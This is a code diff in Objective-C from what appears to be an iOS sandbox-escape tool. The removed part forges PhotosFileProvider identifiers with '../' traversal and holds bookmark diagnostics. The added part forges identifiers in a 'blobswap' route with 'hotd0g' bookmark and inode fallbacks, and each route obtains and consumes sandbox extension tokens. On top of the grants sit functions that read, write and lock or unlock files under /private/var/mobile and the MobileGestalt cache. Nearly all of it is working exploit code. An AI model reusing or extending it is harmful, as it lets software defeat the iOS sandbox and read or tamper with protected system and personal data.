-        unsigned long long next = 0;
-        struct dirent *e;
-        while ((e = readdir(d))) {
-            if (!strcmp(e->d_name, want.fileSystemRepresentation)) { next = e->d_ino; break; }
+    unsigned long long currentInode = anchorInode;
+    NSString *currentPath = anchor;
+    for (NSUInteger i = anchorIndex; i < components.count; i++) {
+        NSString *wanted = components[i];
+        NSDictionary *grant = GrantFid(currentInode);
+        if (![grant[@"ok"] boolValue]) return 0;
+        DIR *directory = opendir(currentPath.fileSystemRepresentation);
+        if (!directory) return 0;
+        unsigned long long nextInode = 0;
+        struct dirent *entry;
+        while ((entry = readdir(directory))) {
+            if (!strcmp(entry->d_name, wanted.fileSystemRepresentation)) {
+                nextInode = entry->d_ino;
+                break;
+            }
         }
-        closedir(d);
-        if (!next) return 0;
-        curIno = next;
-        curPath = [curPath stringByAppendingPathComponent:want];
+        closedir(directory);
+        if (!nextInode) return 0;
+        currentInode = nextInode;
+        currentPath = [currentPath stringByAppendingPathComponent:wanted];
     }
-    return curIno;
+    return currentInode;
 }
 
-
-#pragma mark - bookmark diagnostics
-
-
-static NSDictionary<NSNumber *, NSArray *> *BMAllKeys(NSData *bm) {
-    NSMutableDictionary *out = [NSMutableDictionary dictionary];
-    BOOL ok = YES;
-    uint32_t hdr = BMRead32(bm, 12, &ok);
-    if (!ok || hdr < 16 || hdr > bm.length) return out;
-    uint32_t tocOff = BMRead32(bm, hdr, &ok);
-    int guard = 0;
-    while (tocOff && ok && guard++ < 8) {
-        NSUInteger t = hdr + tocOff;
-        uint32_t next = BMRead32(bm, t + 12, &ok);
-        uint32_t count = BMRead32(bm, t + 16, &ok);
-        if (!ok || count > 256) break;
-        for (uint32_t i = 0; i < count; i++) {
-            NSUInteger e = t + 20 + i * 12;
-            uint32_t key = BMRead32(bm, e, &ok);
-            (void)BMRead32(bm, e + 4, &ok);
-            if (!ok) break;
-            uint32_t type = 0;
-            NSData *rec = BMRecordFor(bm, key, &type);
-            if (rec) out[@(key)] = @[@(type), rec];
-        }
-        tocOff = next;
-    }
-    return out;
-}
-
-#pragma mark - reply bookmark, wrapper, and error shape
-
-static id ErrorValueDescription(id value) {
-    if (!value) return [NSNull null];
-    if ([value isKindOfClass:NSURL.class]) return [value path] ?: [value absoluteString];
-    if ([value isKindOfClass:NSData.class])
-        return [NSString stringWithFormat:@"<NSData %lu bytes>", (unsigned long)[value length]];
-    if ([value isKindOfClass:NSString.class] || [value isKindOfClass:NSNumber.class]) return value;
-    if ([value isKindOfClass:NSError.class])
-        return [NSString stringWithFormat:@"NSError %@ %ld", [value domain], (long)[value code]];
-    NSString *description = [[value description] ?: @"<nil>" copy];
-    return description.length <= 1000 ? description : [description substringToIndex:1000];
-}
-
-static NSArray<NSDictionary *> *ErrorChain(NSError *error) {
-    NSMutableArray<NSDictionary *> *chain = [NSMutableArray array];
-    NSError *current = error;
-    for (NSUInteger depth = 0; current && depth < 8; depth++) {
-        NSMutableDictionary *info = [NSMutableDictionary dictionary];
-        for (id key in current.userInfo) {
-            id value = current.userInfo[key];
-            info[[key description]] = [key isEqual:NSUnderlyingErrorKey]
-                ? ErrorValueDescription(value) : ErrorValueDescription(value);
-        }
-        [chain addObject:@{
-            @"domain": current.domain,
-            @"code": @(current.code),
-            @"userInfo": info,
-        }];
-        current = current.userInfo[NSUnderlyingErrorKey];
-        if (![current isKindOfClass:NSError.class]) break;
-    }
-    return chain;
-}
-
-static NSArray<NSString *> *BookmarkKeySummary(NSData *bm) {
-    NSDictionary<NSNumber *, NSArray *> *keys = BMAllKeys(bm);
-    NSMutableArray<NSString *> *out = [NSMutableArray array];
-    for (NSNumber *key in [keys.allKeys sortedArrayUsingSelector:@selector(compare:)]) {
-        NSArray *record = keys[key];
-        [out addObject:[NSString stringWithFormat:@"0x%04x/0x%04x/%lu",
-            key.unsignedIntValue, [record[0] unsignedIntValue],
-            (unsigned long)[record[1] length]]];
-    }
-    return out;
-}
-
-static NSDictionary *ReplyShapeResolveWithReplyTimeout(NSData *bm, NSString *label, NSData **outReply,
-                                                        NSTimeInterval timeout, BOOL releaseScopes) {
-    if (!bm.length) return @{ @"label": label, @"state": @"no-bookmark" };
-    __block id wrapper = nil;
-    __block NSData *reply = nil;
-    __block NSError *replyError = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
-        wrapper = w;
-        reply = b;
-        replyError = e;
-        dispatch_semaphore_signal(sem);
-    }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
-            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
-        DropConnection();
-        return @{ @"label": label, @"state": @"timeout" };
-    }
-
-    NSData *scope = nil, *promiseScope = nil, *originalScope = nil;
-    NSString *url = nil, *promiseURL = nil, *originalURL = nil;
-    id originalWrapper = nil;
-    @try {
-        scope = [wrapper valueForKey:@"scope"];
-        url = [[wrapper valueForKey:@"url"] path];
-        promiseScope = [wrapper valueForKey:@"promiseScope"];
-        promiseURL = [[wrapper valueForKey:@"promiseURL"] path];
-        originalWrapper = [wrapper valueForKey:@"originalDocumentURLWrapper"];
-        originalScope = [originalWrapper valueForKey:@"scope"];
-        originalURL = [[originalWrapper valueForKey:@"url"] path];
-    } @catch (NSException *ex) {
-        return @{ @"label": label, @"state": @"kvc-error", @"error": ex.reason };
-    }
-
-    NSData *replyFPIDData = BMRecordFor(reply, 0x2070, NULL);
-    NSString *replyFPID = replyFPIDData.length
-        ? [[NSString alloc] initWithData:replyFPIDData encoding:NSUTF8StringEncoding] : nil;
-    NSData *inputFPIDData = BMRecordFor(bm, 0x2070, NULL);
-    NSString *inputFPID = inputFPIDData.length
-        ? [[NSString alloc] initWithData:inputFPIDData encoding:NSUTF8StringEncoding] : nil;
-    char magic[5] = {0};
-    if (reply.length >= 4) [reply getBytes:magic range:NSMakeRange(0, 4)];
-
-    NSMutableDictionary *row = [NSMutableDictionary dictionaryWithDictionary:@{
-        @"label": label,
-        @"state": wrapper ? @"wrapper" : @"refused",
-        @"error": replyError.localizedDescription ?: @"",
-        @"errorChain": ErrorChain(replyError),
-        @"wrapperClass": wrapper ? NSStringFromClass([wrapper class]) : @"",
-        @"url": NormalizedPrivatePath(url),
-        @"tokenClass": TokenClass(scope),
-        @"tokenBytes": @(scope.length),
-        @"tokenPreview": TokenPreview(scope),
-        @"promiseURL": NormalizedPrivatePath(promiseURL),
-        @"promiseBytes": @(promiseScope.length),
-        @"originalURL": NormalizedPrivatePath(originalURL),
-        @"originalBytes": @(originalScope.length),
-        @"inputBytes": @(bm.length),
-        @"inputFPID": inputFPID ?: @"",
-        @"inputKeys": BookmarkKeySummary(bm),
-        @"replyBytes": @(reply.length),
-        @"replyPresent": @(reply != nil),
-        @"replyEqualsInput": @([reply isEqualToData:bm]),
-        @"replyMagic": reply.length >= 4 ? @(magic) : @"",
-        @"replyFPID": replyFPID ?: @"",
-        @"replyRootFlagBytes": @(BMRecordFor(reply, 0x2030, NULL).length),
-        @"replyNestedVolumeBytes": @(BMRecordFor(reply, 0x2040, NULL).length),
-        @"replyKeys": BookmarkKeySummary(reply),
-    }];
-    if (outReply) *outReply = reply;
-    int releaseErrors = 0;
-    if (scope.length) {
-        int64_t handle = ConsumeScope(scope);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (promiseScope.length) {
-        int64_t handle = ConsumeScope(promiseScope);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (originalScope.length) {
-        int64_t handle = ConsumeScope(originalScope);
-        if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
-    }
-    if (releaseScopes) row[@"releaseErrorCount"] = @(releaseErrors);
-    return row;
-}
-
-static NSDictionary *ReplyShapeResolveWithReply(NSData *bm, NSString *label, NSData **outReply) {
-    return ReplyShapeResolveWithReplyTimeout(bm, label, outReply, 5, NO);
-}
-
-static NSDictionary *ReplyShapeResolve(NSData *bm, NSString *label) {
-    return ReplyShapeResolveWithReply(bm, label, NULL);
-}
-
-#pragma mark - relative path traversal probes
-
-static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString *item, NSString *expectedPath) {
-    NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider", @"", item);
-    NSString *err = nil;
-    NSData *forged = RebuildWithKey(carrier, 0x2070,
-        [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &err);
-    if (!forged)
-        return @{ @"ok": @NO, @"error": err ?: @"rebuild failed" };
-    forged = BMWithoutExtensions(forged);
-    int beforeFD = expectedPath.length ? open(expectedPath.fileSystemRepresentation, O_RDONLY) : -1;
-    int beforeError = beforeFD < 0 ? errno : 0;
-    if (beforeFD >= 0) close(beforeFD);
-    NSMutableDictionary *row = [ReplyShapeResolve(forged, item) mutableCopy];
-    NSString *standardized = NormalizedPrivatePath([row[@"url"] stringByStandardizingPath]);
-    BOOL urlMatches = expectedPath.length && [standardized isEqualToString:expectedPath];
-    NSString *target = expectedPath.length ? expectedPath : row[@"url"];
-    int afterFD = target.length ? open(target.fileSystemRepresentation, O_RDONLY) : -1;
-    int afterError = afterFD < 0 ? errno : 0;
-    unsigned long long afterIno = 0;
-    if (afterFD >= 0) {
-        struct stat st;
-        if (fstat(afterFD, &st) == 0) afterIno = st.st_ino;
-        close(afterFD);
-    }
-    row[@"expectedPath"] = expectedPath ?: @"";
-    row[@"standardizedResolvedPath"] = standardized ?: @"";
-    row[@"urlMatches"] = @(urlMatches);
-    row[@"beforeOpenError"] = @(beforeError);
-    row[@"afterOpenError"] = @(afterError);
-    row[@"afterWritable"] = @(target.length && access(target.fileSystemRepresentation, W_OK) == 0);
-    row[@"afterInode"] = @(afterIno);
-    row[@"newOpenAccess"] = @(expectedPath.length && urlMatches && beforeFD < 0 && afterFD >= 0);
-    row[@"bytesRead"] = @0;
-    return row;
-}
-
-NSDictionary *hd_photos_grant(NSString *path) {
-    NSString *mobileRoot = @"/private/var/mobile";
-    NSString *mediaRoot = @"/private/var/mobile/Media";
-    NSString *libraryRoot = @"/private/var/mobile/Library";
-    NSString *containersRoot = @"/private/var/mobile/Containers";
-    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
-    if (!gProxy) hd_connect();
-    NSData *carrier = nil;
-    NSString *blob = nil, *domain = nil;
-    if (!FPCarrier(&carrier, &blob, &domain)) return @{ @"ok": @NO, @"stage": @"carrier", @"error": @"no carrier" };
-
-    // PhotosFileProvider's own tree sits four levels under Containers. Climbing
-    // out with "../" reaches Containers (4), the mobile home (5), Media (5, then
-    // into Media) and Library (5, then into Library). Reference: WQFiles
-    // wq_hd_photos_item().
-    NSString *item = nil;
-    if ([canonical isEqualToString:mobileRoot]) {
-        item = @"../../../../..";
-    } else if ([canonical isEqualToString:mediaRoot]) {
-        item = @"../../../../../Media";
-    } else if ([canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
-        item = [@"../../../../../Media" stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
-    } else if ([canonical isEqualToString:libraryRoot]) {
-        item = @"../../../../../Library";
-    } else if ([canonical hasPrefix:[libraryRoot stringByAppendingString:@"/"]]) {
-        item = [@"../../../../../Library" stringByAppendingString:[canonical substringFromIndex:libraryRoot.length]];
-    } else if ([canonical isEqualToString:containersRoot]) {
-        item = @"../../../..";
-    } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
-        item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
-    } else if ([canonical hasPrefix:@"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache"]) {
-        // Climb one level above the mobile home to /private/var and reach the
-        // MobileGestalt SystemGroup cache directly. This avoids read-only
-        // bookmark grants on builds where the cache is otherwise readable but
-        // not writable.
-        NSString *relative = [canonical substringFromIndex:[@"/private/var/" length]];
-        item = [@"../../../../../../" stringByAppendingString:relative];
+static NSDictionary *hd_fid_grant(NSString *path) {
+    unsigned long long inode = 0;
+    struct stat status;
+    if (lstat(path.fileSystemRepresentation, &status) == 0) {
+        inode = status.st_ino;
     } else {
-        return @{ @"ok": @NO, @"stage": @"unsupported",
-                  @"error": @"path must be under /private/var/mobile, Media, Library or Containers" };
+        NSNumber *known = BuildInoMap()[path];
+        if (known) inode = known.unsignedLongLongValue;
     }
-
-    NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
-    // A resolved-path mismatch is not fatal: the token can cover a parent and
-    // the open check is what decides. Reference: WQFiles wq_hd_try_photos().
-    result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
-                      [result[@"tokenBytes"] unsignedLongLongValue] > 0 &&
-                      [result[@"afterOpenError"] intValue] == 0);
-    return result;
+    if (!inode) inode = ResolveInodeByWalk(path);
+    if (!inode) {
+        return @{ @"ok": @NO, @"stage": @"inode",
+                  @"detail": @"could not resolve the directory inode" };
+    }
+    return GrantFid(inode);
 }
 
+static NSDictionary *hd_bookmark_grant(NSString *path) {
+    struct stat status;
+    if (lstat(path.fileSystemRepresentation, &status) != 0) {
+        int code = errno;
+        return @{ @"ok": @NO, @"stage": @"lstat", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+    NSString *bookmarkError = nil;
+    NSData *bookmark = BookmarkFor(path, &bookmarkError);
+    if (!bookmark.length) {
+        return @{ @"ok": @NO, @"stage": @"bookmark",
+                  @"detail": bookmarkError ?: @"could not create a bookmark" };
+    }
+    NSString *url = nil;
+    NSString *error = nil;
+    NSData *scope = nil;
+    if (!ResolveOnceTimeout(bookmark, &url, &scope, &error, 8)) {
+        if (ConnectionLost()) {
+            return @{ @"ok": @NO, @"stage": @"interrupted",
+                      @"detail": @"the XPC connection was interrupted" };
+        }
+        return @{ @"ok": @NO, @"stage": @"resolve",
+                  @"detail": error ?: @"no scope token in the reply" };
+    }
+    int64_t handle = ConsumeScope(scope);
+    if (handle < 0) {
+        return @{ @"ok": @NO, @"stage": @"consume",
+                  @"detail": @"the sandbox extension could not be consumed" };
+    }
+    NSString *resolved = NormalizedPrivatePath(url);
+    L(@"grant(bookmark): %@ -> %@ (handle %lld)", path,
+      resolved.length ? resolved : @"?", handle);
+    return @{ @"ok": @YES, @"stage": @"done",
+              @"path": resolved.length ? resolved : path,
+              @"handle": @(handle) };
+}
 
+NSDictionary *hd_grant_path(NSString *path) {
+    if (!path.length) {
+        return @{ @"ok": @NO, @"stage": @"path", @"detail": @"empty path" };
+    }
+    // Reuses a live connection and reconnects after an interruption.
+    NSDictionary *connection = hd_connect();
+    if (![connection[@"ok"] boolValue]) return connection;
+    if (ConnectionLost()) {
+        return @{ @"ok": @NO, @"stage": @"interrupted",
+                  @"detail": @"the XPC connection was interrupted" };
+    }
+
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    L(@"grant: %@", canonical);
+
+    // blobswap first: the carrier's FileProvider identifier is forged to reach
+    // Media, Containers, and Library. If the daemon refuses that route, keep
+    // going on hotd0g's LocalStorage/bookmark routes so no tool regresses.
+    NSDictionary *blobswapFailure = nil;
+    if (hd_has_carrier() && BSRelativePath(canonical) != nil) {
+        NSDictionary *blobswap = hd_blobswap_grant(canonical);
+        if ([blobswap[@"ok"] boolValue]) return blobswap;
+        blobswapFailure = blobswap;
+        L(@"blobswap grant failed at %@ (%@); falling back to hotd0g",
+          blobswap[@"stage"], blobswap[@"detail"]);
+        // A failed resolve can invalidate the connection; reconnect so the
+        // hotd0g fallback is not doomed by the previous attempt.
+        if (ConnectionLost()) {
+            NSDictionary *reconnected = hd_connect();
+            if (![reconnected[@"ok"] boolValue]) return reconnected;
+        }
+    }
+
+    NSDictionary *legacy = nil;
+    if ([canonical isEqualToString:@"/private/var/mobile/Library"] ||
+        [canonical hasPrefix:@"/private/var/mobile/Library/"]) {
+        legacy = hd_fid_grant(canonical);
+    } else {
+        legacy = hd_bookmark_grant(canonical);
+    }
+    if ([legacy[@"ok"] boolValue] || !blobswapFailure) return legacy;
+
+    // Report both failures: "could not build the carrier bookmark" alone hides
+    // why the selected carrier was rejected.
+    return @{ @"ok": @NO, @"stage": @"grant",
+              @"detail": [NSString stringWithFormat:@"blobswap: %@; hotd0g: %@",
+                          blobswapFailure[@"detail"] ?: @"failed",
+                          legacy[@"detail"] ?: @"failed"],
+              @"blobswapStage": blobswapFailure[@"stage"] ?: @"",
+              @"legacyStage": legacy[@"stage"] ?: @"" };
+}
+
+#pragma mark - grant cache
+
+static NSMutableSet<NSString *> *gGranted = nil;
+
+static NSLock *GrantedLock(void) {
+    static NSLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSLock new]; });
+    return lock;
+}
+
+static BOOL IsGranted(NSString *directory) {
+    NSLock *lock = GrantedLock();
+    [lock lock];
+    if (!gGranted) gGranted = [NSMutableSet set];
+    BOOL granted = [gGranted containsObject:directory];
+    [lock unlock];
+    return granted;
+}
+
+static void MarkGranted(NSString *directory, BOOL granted) {
+    NSLock *lock = GrantedLock();
+    [lock lock];
+    if (!gGranted) gGranted = [NSMutableSet set];
+    if (granted) [gGranted addObject:directory];
+    else [gGranted removeObject:directory];
+    [lock unlock];
+}
+
+static NSDictionary *EnsureGranted(NSString *directory) {
+    if (IsGranted(directory)) {
+        return @{ @"ok": @YES, @"stage": @"done", @"detail": @"already granted" };
+    }
+    NSDictionary *grant = hd_grant_path(directory);
+    if ([grant[@"ok"] boolValue]) MarkGranted(directory, YES);
+    return grant;
+}
+
+static NSDictionary *GrantFailure(NSDictionary *grant) {
+    return @{ @"ok": @NO, @"stage": @"grant",
+              @"grantStage": grant[@"stage"] ?: @"",
+              @"detail": grant[@"detail"] ?: @"access was not granted" };
+}
+
+#pragma mark - file access
+
+NSDictionary *hd_read_file(NSString *path) {
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    if (!canonical.length) {
+        return @{ @"ok": @NO, @"stage": @"path", @"detail": @"empty path" };
+    }
+    NSString *directory = [canonical stringByDeletingLastPathComponent];
+    NSDictionary *grant = EnsureGranted(directory);
+    if (![grant[@"ok"] boolValue]) return GrantFailure(grant);
+
+    const char *filePath = canonical.fileSystemRepresentation;
+    int fd = filePath ? open(filePath, O_RDONLY) : -1;
+    if (fd < 0 && (errno == EACCES || errno == EPERM)) {
+        MarkGranted(directory, NO);
+        grant = EnsureGranted(directory);
+        if ([grant[@"ok"] boolValue]) {
+            fd = filePath ? open(filePath, O_RDONLY) : -1;
+        }
+    }
+    if (fd < 0) {
+        int code = filePath ? errno : EINVAL;
+        return @{ @"ok": @NO, @"stage": @"open", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+
+    NSMutableData *data = [NSMutableData data];
+    uint8_t buffer[65536];
+    for (;;) {
+        ssize_t count = read(fd, buffer, sizeof(buffer));
+        if (count < 0) {
+            int code = errno;
+            close(fd);
+            return @{ @"ok": @NO, @"stage": @"read", @"errnoValue": @(code),
+                      @"detail": ErrnoDetail(code) };
+        }
+        if (count == 0) break;
+        [data appendBytes:buffer length:(NSUInteger)count];
+    }
+    close(fd);
+    L(@"read %@: %lu bytes", canonical, (unsigned long)data.length);
+    return @{ @"ok": @YES, @"stage": @"done", @"data": data };
+}
+
+NSDictionary *hd_write_file(NSString *path, NSData *data) {
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    if (!canonical.length || !data) {
+        return @{ @"ok": @NO, @"stage": @"path", @"detail": @"invalid argument" };
+    }
+    NSString *directory = [canonical stringByDeletingLastPathComponent];
+    NSDictionary *grant = EnsureGranted(directory);
+    if (![grant[@"ok"] boolValue]) return GrantFailure(grant);
+
+    const char *filePath = canonical.fileSystemRepresentation;
+    int fd = filePath ? open(filePath, O_WRONLY | O_TRUNC) : -1;
+    if (fd < 0 && (errno == EACCES || errno == EPERM)) {
+        MarkGranted(directory, NO);
+        grant = EnsureGranted(directory);
+        if ([grant[@"ok"] boolValue]) {
+            fd = filePath ? open(filePath, O_WRONLY | O_TRUNC) : -1;
+        }
+    }
+    if (fd < 0) {
+        int code = filePath ? errno : EINVAL;
+        return @{ @"ok": @NO, @"stage": @"open", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+
+    const uint8_t *bytes = data.bytes;
+    NSUInteger remaining = data.length;
+    while (remaining > 0) {
+        ssize_t count = write(fd, bytes, remaining);
+        if (count <= 0) {
+            int code = (count < 0) ? errno : EIO;
+            close(fd);
+            return @{ @"ok": @NO, @"stage": @"write", @"errnoValue": @(code),
+                      @"detail": ErrnoDetail(code) };
+        }
+        bytes += count;
+        remaining -= (NSUInteger)count;
+    }
+    fsync(fd);
+    close(fd);
+    L(@"write %@: %lu bytes", canonical, (unsigned long)data.length);
+    return @{ @"ok": @YES, @"stage": @"done" };
+}
+
+#pragma mark - file lock
+
+NSDictionary *hd_file_flags(NSString *path) {
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    if (!canonical.length) {
+        return @{ @"ok": @NO, @"stage": @"path", @"detail": @"empty path" };
+    }
+    NSString *directory = [canonical stringByDeletingLastPathComponent];
+    NSDictionary *grant = EnsureGranted(directory);
+    if (![grant[@"ok"] boolValue]) return GrantFailure(grant);
+
+    const char *filePath = canonical.fileSystemRepresentation;
+    struct stat info;
+    int rc = filePath ? lstat(filePath, &info) : -1;
+    if (rc != 0 && (errno == EACCES || errno == EPERM)) {
+        MarkGranted(directory, NO);
+        grant = EnsureGranted(directory);
+        if ([grant[@"ok"] boolValue]) {
+            rc = filePath ? lstat(filePath, &info) : -1;
+        }
+    }
+    if (rc != 0) {
+        int code = filePath ? errno : EINVAL;
+        return @{ @"ok": @NO, @"stage": @"lstat", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+
+    BOOL locked = (info.st_flags & UF_IMMUTABLE) != 0;
+    return @{ @"ok": @YES, @"stage": @"done", @"flags": @(info.st_flags),
+              @"locked": @(locked) };
+}
+
+NSDictionary *hd_set_file_locked(NSString *path, BOOL locked) {
+    NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+    if (!canonical.length) {
+        return @{ @"ok": @NO, @"stage": @"path", @"detail": @"empty path" };
+    }
+    NSString *directory = [canonical stringByDeletingLastPathComponent];
+    NSDictionary *grant = EnsureGranted(directory);
+    if (![grant[@"ok"] boolValue]) return GrantFailure(grant);
+
+    const char *filePath = canonical.fileSystemRepresentation;
+    struct stat info;
+    int rc = filePath ? lstat(filePath, &info) : -1;
+    if (rc != 0 && (errno == EACCES || errno == EPERM)) {
+        MarkGranted(directory, NO);
+        grant = EnsureGranted(directory);
+        if ([grant[@"ok"] boolValue]) {
+            rc = filePath ? lstat(filePath, &info) : -1;
+        }
+    }
+    if (rc != 0) {
+        int code = filePath ? errno : EINVAL;
+        return @{ @"ok": @NO, @"stage": @"lstat", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+
+    // Only the user-immutable flag is touched; every other flag keeps its value.
+    __uint32_t wanted = locked ? (info.st_flags | UF_IMMUTABLE)
+                               : (info.st_flags & ~(__uint32_t)UF_IMMUTABLE);
+    if (wanted == info.st_flags) {
+        return @{ @"ok": @YES, @"stage": @"done", @"locked": @(locked),
+                  @"detail": locked ? @"already locked" : @"already unlocked" };
+    }
+
+    rc = filePath ? chflags(filePath, wanted) : -1;
+    if (rc != 0 && (errno == EACCES || errno == EPERM)) {
+        // A stale access grant also shows up as EPERM, so renew it once.
+        MarkGranted(directory, NO);
+        grant = EnsureGranted(directory);
+        if ([grant[@"ok"] boolValue]) {
+            rc = filePath ? chflags(filePath, wanted) : -1;
+        }
+    }
+    if (rc != 0) {
+        int code = filePath ? errno : EINVAL;
+        L(@"chflags %@ failed: %@", canonical, ErrnoDetail(code));
+        return @{ @"ok": @NO, @"stage": @"chflags", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+
+    struct stat check;
+    if (!filePath || lstat(filePath, &check) != 0) {
+        int code = filePath ? errno : EINVAL;
+        return @{ @"ok": @NO, @"stage": @"lstat", @"errnoValue": @(code),
+                  @"detail": ErrnoDetail(code) };
+    }
+    BOOL nowLocked = (check.st_flags & UF_IMMUTABLE) != 0;
+    L(@"chflags %@: locked=%d (flags 0x%lx -> 0x%lx)", canonical, nowLocked,
+      (unsigned long)info.st_flags, (unsigned long)check.st_flags);
+    if (nowLocked != locked) {
+        return @{ @"ok": @NO, @"stage": @"verify", @"locked": @(nowLocked),
+                  @"detail": locked ? @"the immutable flag was not kept"
+                                    : @"the immutable flag could not be cleared" };
+    }
+    return @{ @"ok": @YES, @"stage": @"done", @"locked": @(nowLocked) };
+}
